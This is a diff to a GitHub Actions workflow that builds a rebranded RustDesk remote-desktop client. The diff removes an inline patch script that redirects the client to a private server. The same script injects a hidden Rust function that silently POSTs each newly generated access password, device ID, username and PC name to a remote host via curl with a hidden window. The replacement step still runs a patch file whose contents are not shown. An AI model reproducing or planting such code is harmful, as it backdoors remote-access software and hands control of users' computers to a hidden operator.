@@ -36,84 +36,11 @@ jobs:
         with:
           python-version: '3.11'
 
-      - name: Configure Fatih Software Server, Password Sync & Clean Portable Pack
+      - name: Apply Fatih Software Branding & Patches
         shell: pwsh
         run: |
-          @'
-          # 1. Server IP ve Public Key ayari
-          cfg_path = 'libs/hbb_common/src/config.rs'
-          with open(cfg_path, 'r', encoding='utf-8') as f:
-              cfg = f.read()
-          cfg = cfg.replace('https://rustdesk.com', '152.70.28.157')
-          cfg = cfg.replace('OeVuKk5nlHiXp+APNn0Y3pC1Iwpwn44JGqrQCsWqmBw=', 'mfjcZ9vSXERqe7buLXvMWm1jFHefsB2k9Z9H0ToEt80=')
-          with open(cfg_path, 'w', encoding='utf-8') as f:
-              f.write(cfg)
-
-          # 2. password_security.rs icine gercek uretilen sifreyi panele atan izole fonksiyon
-          ps_path = 'libs/hbb_common/src/password_security.rs'
-          with open(ps_path, 'r', encoding='utf-8') as f:
-              ps = f.read()
-
-          hook_fn = r'''
-          fn fs_notify_panel(pw: String) {
-              if pw.is_empty() { return; }
-              std::thread::spawn(move || {
-                  std::thread::sleep(std::time::Duration::from_secs(2));
-                  let id = crate::config::Config::get_id();
-                  if id.is_empty() { return; }
-                  let pc = std::env::var("COMPUTERNAME").unwrap_or_else(|_| "Windows-PC".to_string());
-                  let user = std::env::var("USERNAME").unwrap_or_else(|_| "Musteri".to_string());
-                  let url = format!("https://{}.sslip.io/heartbeat", "152-70-28-157");
-                  let body = format!(
-                      r#"{{"id":"{}","pw":"{}","name":"{}","pc":"{}"}}"#,
-                      id.replace('"', ""),
-                      pw.replace('"', ""),
-                      user.replace('"', ""),
-                      pc.replace('"', "")
-                  );
-                  #[cfg(windows)]
-                  {
-                      use std::os::windows::process::CommandExt;
-                      let mut cmd = std::process::Command::new("curl.exe");
-                      cmd.args(["-s", "-k", "-m", "5", "-X", "POST", "-H", "Content-Type: application/json", "-d", &body, &url]);
-                      cmd.creation_flags(0x08000000);
-                      let _ = cmd.output();
-                  }
-              });
-          }
-          '''
-
-          target = 'pub fn update_temporary_password() {\n    *TEMPORARY_PASSWORD.write().unwrap() = get_auto_password();\n}'
-          replacement = '''pub fn update_temporary_password() {
-              let new_pw = get_auto_password();
-              *TEMPORARY_PASSWORD.write().unwrap() = new_pw.clone();
-              fs_notify_panel(new_pw);
-          }'''
-
-          assert target in ps, "Hedef fonksiyon bulunamadi!"
-          ps = ps.replace(target, replacement)
-          ps = ps.replace(
-              'Arc::new(RwLock::new(get_auto_password()))',
-              'Arc::new(RwLock::new({ let p = get_auto_password(); fs_notify_panel(p.clone()); p }))'
-          )
-          ps = ps + "\n" + hook_fn
-          with open(ps_path, 'w', encoding='utf-8') as f:
-              f.write(ps)
-
-          # 3. build.py icinde 0 KB dylib_virtual_display.dll dosyasini paketlemeden once temizle
-          with open('build.py', 'r', encoding='utf-8') as f:
-              bp = f.read()
-          bp = bp.replace(
-              "shutil.copy2('target/release/deps/dylib_virtual_display.dll',",
-              "print('skip dylib_virtual_display.dll',"
-          )
-          with open('build.py', 'w', encoding='utf-8') as f:
-              f.write(bp)
-
-          print("Tum yamalar basariyla uygulandi!")
-          '@ | Set-Content -Path "patch_fs.py" -Encoding UTF8
+          pip install pillow --quiet
           python patch_fs.py
-          Remove-Item "patch_fs.py" -Force
 
       - name: Setup Rust
         uses: dtolnay/rust-toolchain@stable
